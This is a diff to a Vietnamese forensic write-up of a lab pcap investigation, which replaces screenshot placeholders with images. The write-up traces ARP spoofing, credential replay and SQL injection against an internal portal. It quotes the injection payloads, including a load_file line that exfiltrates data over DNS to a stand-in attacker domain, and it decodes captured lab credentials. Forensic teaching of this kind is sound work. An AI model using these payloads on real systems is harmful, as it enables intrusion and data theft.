@@ -15,10 +15,13 @@
    ```text
    http.host == "portal.svl.local"
    ```
-2. Mở thêm **Statistics → Conversations → tab IPv4** để đối chiếu lưu lượng chính.
-3. Quan sát cột **Destination** của toàn bộ 140 HTTP request gửi đến `Host: portal.svl.local` (ví dụ gói `4021`, `5231`, `5241`, `5276`), đồng thời xem header phản hồi từ server (ví dụ gói `5233` có `Server: nginx/1.24.0`).
+<img width="1919" height="1199" alt="image" src="https://github.com/user-attachments/assets/c0bb1276-b93f-4044-ac68-34c4de4314bf" />
 
-> **[📸 CHỤP ẢNH 1]:** Màn hình Wireshark với bộ lọc `http.host == "portal.svl.local"` cho thấy IP đích `172.20.0.10` và phần header `Host: portal.svl.local` / `Server: nginx/1.24.0`.
+2. Mở thêm **Statistics → Conversations → tab IPv4** để đối chiếu lưu lượng chính.
+<img width="1918" height="874" alt="image" src="https://github.com/user-attachments/assets/eb8c4679-0932-4581-bbda-5bacf4b4ee43" />
+
+4. Quan sát cột **Destination** của toàn bộ 140 HTTP request gửi đến `Host: portal.svl.local` (ví dụ gói `4021`, `5231`, `5241`, `5276`), đồng thời xem header phản hồi từ server (ví dụ gói `5233` có `Server: nginx/1.24.0`).
+<img width="1244" height="473" alt="image" src="https://github.com/user-attachments/assets/71fe09f6-1b49-4a53-816d-b23d1dd4273f" />
 
 ### Kết luận
 - IP của web server `portal.svl.local` là **`172.20.0.10`** (MAC `02:42:ac:14:00:0a`, chạy `nginx/1.24.0` trên cổng TCP/80).
@@ -33,17 +36,21 @@
    ```text
    http.authorization
    ```
+<img width="1919" height="540" alt="image" src="https://github.com/user-attachments/assets/2b06d386-0cc4-48a8-951c-fa170bf410d3" />
+
 2. Quan sát phiên đăng nhập đầu tiên của nhân viên từ IP `172.20.0.25`:
    - Gói **`5231`**: `GET /admin/` (chưa có header xác thực) → Server trả gói **`5233`**: `401 Unauthorized` kèm `WWW-Authenticate: Basic realm="SVL Admin"`.
    - Gói **`5241`** (`GET /admin/`), **`5251`** (`GET /admin/dashboard.php`), **`5261`** (`GET /admin/payroll.php?month=12`): client gửi kèm header:
      ```http
      Authorization: Basic dGhhby5uZ3V5ZW46VGhAbyMyMDI0IQ==
      ```
+<img width="1241" height="437" alt="image" src="https://github.com/user-attachments/assets/0e626da2-ee8c-4c64-bdc1-606778ee8378" />
+
 3. Chuột phải vào gói `5241` → **Follow → HTTP Stream** để xem rõ request/response.
 4. Copy chuỗi `dGhhby5uZ3V5ZW46VGhAbyMyMDI0IQ==` đưa vào **CyberChef → From Base64** (hoặc xem trực tiếp mục `Credentials` mà Wireshark tự giải mã trong phần `Authorization` của gói `5241`).
 
-> **[📸 CHỤP ẢNH 2]:** Cửa sổ **Follow HTTP Stream** của gói `5241` (hoặc chi tiết gói `5241` mở rộng mục `Hypertext Transfer Protocol → Authorization`), thấy rõ chuỗi `Basic dGhhby5uZ3V5ZW46VGhAbyMyMDI0IQ==` và kết quả giải mã `thao.nguyen:Th@o#2024!`.
-> **[📸 CHỤP ẢNH 3] *(tùy chọn)*:** Màn hình CyberChef giải mã Base64 ra `thao.nguyen:Th@o#2024!`.
+<img width="1919" height="1199" alt="image" src="https://github.com/user-attachments/assets/d8b38b36-69f3-4760-ae32-cb316c2d6301" />
+
 
 ### Kết luận
 - **Username:** `thao.nguyen`
@@ -62,7 +69,8 @@
    - Giá trị **TTL = 64** (không bị giảm qua router trung gian).
    - Máy này gửi trực tiếp 5 gói **ARP Reply** giả mạo (gói `5268–5272`) tới địa chỉ broadcast `ff:ff:ff:ff:ff:ff` ở tầng Layer 2 — hành động chỉ có thể thực hiện trong cùng broadcast domain nội bộ.
 
-> **[📸 CHỤP ẢNH 4]:** Chi tiết gói `5276` mở rộng mục `Ethernet II` (MAC nguồn `00:0c:29:5f:a3:37`) và `Internet Protocol Version 4` (Src IP `172.20.0.37`, TTL `64`).
+<img width="1919" height="1199" alt="image" src="https://github.com/user-attachments/assets/785a53d4-4ee2-41e5-abd0-8453fb36f0aa" />
+
 
 ### Kết luận
 - Kẻ tấn công ở **bên trong mạng LAN nội bộ (`172.20.0.0/24`)**. *(Địa chỉ IP public duy nhất trong pcap là `185.125.190.36` chỉ là traffic nền cập nhật gói `deb.mirror.example.net` của web server `172.20.0.10`.)*
@@ -83,7 +91,8 @@
    - Gói **`5346`**: `GET /admin/report.php?q=1' UNION SELECT k,v FROM config-- -` → trả về gói **`5348`** (`200 OK`) chứa trực tiếp dữ liệu bảng `config`.
    - Các gói **`5356, 5368, 5380, 5392, 5404, 5416, 5428, 5440`**: dùng `1' UNION SELECT load_file(CONCAT('\\\\s{0..7}.{chunk}.k7x2z.research-example.net\\x')),2-- -` để ép MySQL thực hiện truy vấn DNS ra ngoài (Out-of-Band DNS Exfiltration).
 
-> **[📸 CHỤP ẢNH 5]:** Danh sách các gói sau khi lọc `ip.src == 172.20.0.37 && http` thể hiện rõ chuỗi tấn công SQL Injection trên `/admin/report.php?q=...`.
+<img width="1919" height="470" alt="image" src="https://github.com/user-attachments/assets/297e5fa6-e820-4742-8c4c-21115b3b0da2" />
+
 
 ### Kết luận
 - **(a) Điểm yếu giai đoạn 1 (lấy thông tin đăng nhập):** Khu quản trị `/admin` sử dụng **HTTP Basic Authentication trên giao thức HTTP không mã hóa (chưa có HTTPS/TLS)** nên thông tin đăng nhập chỉ được encode Base64 và truyền dạng rõ trên mạng; đồng thời mạng LAN không có cơ chế chống giả mạo ARP (như Dynamic ARP Inspection).
@@ -97,9 +106,11 @@
 1. Dùng bộ lọc `arp` trong Wireshark để xem toàn bộ 10 gói ARP trong file:
    - Gói **`1, 2, 3, 5`** (`19:00:02Z–19:00:06Z`): xác nhận gateway/DNS hợp lệ `172.20.0.1` có MAC thật là **`02:42:ac:14:00:01`**.
    - Gói **`5268, 5269, 5270, 5271, 5272`** (`19:00:09.477Z–19:00:14.277Z`, lặp mỗi 1,2 giây): máy có MAC **`00:0c:29:5f:a3:37`** (chính là `172.20.0.37`) liên tục phát **5 gói Gratuitous ARP Reply giả mạo** (`172.20.0.1 is at 00:0c:29:5f:a3:37`) tới broadcast `ff:ff:ff:ff:ff:ff`.
+<img width="1919" height="338" alt="image" src="https://github.com/user-attachments/assets/dfc4c055-94f8-40de-8e7e-f19a2a052c6c" />
 2. Đối chiếu header `Authorization` giữa gói `5241` (của `172.20.0.25`) và gói `5276` (của `172.20.0.37`): trùng khớp hoàn toàn chuỗi `Basic dGhhby5uZ3V5ZW46VGhAbyMyMDI0IQ==`.
 
-> **[📸 CHỤP ẢNH 6]:** Màn hình Wireshark với bộ lọc `arp`, làm nổi bật MAC thật của `172.20.0.1` (`02:42:ac:14:00:01`) ở gói `1–5` và 5 gói ARP Reply giả mạo từ `00:0c:29:5f:a3:37` ở gói `5268–5272`.
+<img width="1828" height="1038" alt="image" src="https://github.com/user-attachments/assets/e6da154a-eb3a-480c-95a5-634c0fb1974c" />
+
 
 ### Kết luận
 - Kẻ tấn công vào khu `/admin` bằng cách **dùng lại (credential replay)** tài khoản của **chị Thu Thảo** (`thao.nguyen` / `Th@o#2024!`).
@@ -118,7 +129,7 @@
    - 5 domain nền chỉ xuất hiện đúng 1 cặp query/response mỗi tên: `portal.svl.local`, `deb.mirror.example.net`, `time.cloudflare.com`, `update.svl.local`, `mail.svl.local`.
    - **8 cặp query/response bất thường** (gói `5363–5448`) được web server `172.20.0.10` gửi liên tiếp tới DNS server `172.20.0.1:53`, đều có dạng `s<0..7>.<chuỗi_mã_hóa>.k7x2z.research-example.net`.
 
-> **[📸 CHỤP ẢNH 7]:** Màn hình Wireshark với bộ lọc `dns` (hoặc `dns.qry.name contains "k7x2z"`), hiển thị rõ 8 truy vấn DNS bất thường gửi tới domain `k7x2z.research-example.net`.
+<img width="1919" height="1199" alt="image" src="https://github.com/user-attachments/assets/26ef9e0b-5666-42a9-b3cd-98b075f10c03" />
 
 ### Kết luận
 - Domain kẻ tấn công dùng để nhận dữ liệu rò rỉ là: **`k7x2z.research-example.net`**.
@@ -138,6 +149,9 @@
      - `s5` (pkt `5423/5424`, `rcode=0` No error): `oy5ucucj`
      - `s6` (pkt `5435/5436`, `rcode=0` No error): `hvvtgoly`
      - `s7` (pkt `5447/5448`, `rcode=0` No error): `li3saiba`
+
+<img width="1919" height="291" alt="image" src="https://github.com/user-attachments/assets/18b91e01-13d6-405e-bf48-2959fb662273" />
+
    - Giải mã từng mảnh bằng **CyberChef → From Base32** (chữ thường, không padding `=`; mảnh `s7` đệm thêm 3 dấu cách cuối):
 
      | Mảnh | DNS Query / Response | Subdomain | Giải mã Base32 | Trạng thái DNS |
@@ -151,6 +165,8 @@
      | `s6` | 5435 / 5436 | `hvvtgoly` | `=k39x` | Thành công (`No error`) |
      | `s7` | 5447 / 5448 | `li3saiba` | `Z7   ` | Thành công (`No error`) |
 
+<img width="1137" height="680" alt="image" src="https://github.com/user-attachments/assets/e3301efb-a0d0-4518-bd61-28408acd5a7f" />
+
 2. **Đối chiếu với kênh HTTP (in-band SQLi):**
    - Chuột phải gói **`5346`** (`UNION SELECT k,v FROM config-- -`) → **Follow → HTTP Stream** để xem gói phản hồi **`5348`**.
    - Body HTML trả về nguyên văn:
@@ -158,9 +174,7 @@
      <table><tr><td>db_pw</td><td>SVL_DB_PW=Pr0d_8f3a2c9d!Sv;API=k39xZ7</td></tr></table>
      ```
 
-> **[📸 CHỤP ẢNH 8]:** Gói DNS response `5400` cho thấy mảnh `s3.hbtdgyjs.k7x2z.research-example.net` bị `Server failure (SERVFAIL)`.
-> **[📸 CHỤP ẢNH 9]:** CyberChef giải mã Base32 chuỗi ghép `knleyx2eijpvavz5kbzdazc7hbtdgyjsmm4wiiktoy5ucucjhvvtgolyli3saiba` ra `SVL_DB_PW=Pr0d_8f3a2c9d!Sv;API=k39xZ7`.
-> **[📸 CHỤP ẢNH 10]:** **Follow HTTP Stream** của gói `5346 / 5348` cho thấy kẻ tấn công đã nhận nguyên văn `SVL_DB_PW=Pr0d_8f3a2c9d!Sv;API=k39xZ7` qua in-band UNION SQLi.
+<img width="1665" height="449" alt="image" src="https://github.com/user-attachments/assets/b887bc41-a537-44d7-8b97-cc6735e27357" />
 
 ### Kết luận
 - **Giá trị thật đầy đủ:** **`SVL_DB_PW=Pr0d_8f3a2c9d!Sv;API=k39xZ7`** (37 ký tự).
@@ -188,7 +202,9 @@
    ```
    → Kết quả **0 gói tin**. Trong toàn bộ file `svl_portal.pcap` không có gói tin nào mang thông tin hostname/tên máy.
 
-> **[📸 CHỤP ẢNH 11]:** So sánh header HTTP (User-Agent, Src IP, Src MAC) giữa gói `5241` (chị Thu Thảo — `172.20.0.25`, `b4:2e:99:1a:7c:25`, `Firefox/121.0`) và gói `5276` (kẻ tấn công — `172.20.0.37`, `00:0c:29:5f:a3:37`, `python-requests/2.31.0`).
+
+<img width="1828" height="1038" alt="image" src="https://github.com/user-attachments/assets/cc013013-8d07-4964-931b-e951e84bca5b" />
+
 
 ### Kết luận
 - **Không nên nghi ngờ chị Thu Thảo**, vì tài khoản của chị bị đánh cắp và dùng lại từ một thiết bị hoàn toàn khác; máy của chị (`172.20.0.25`) chỉ truy cập nghiệp vụ bình thường bằng trình duyệt Firefox và không thực hiện ARP spoofing hay SQL Injection.
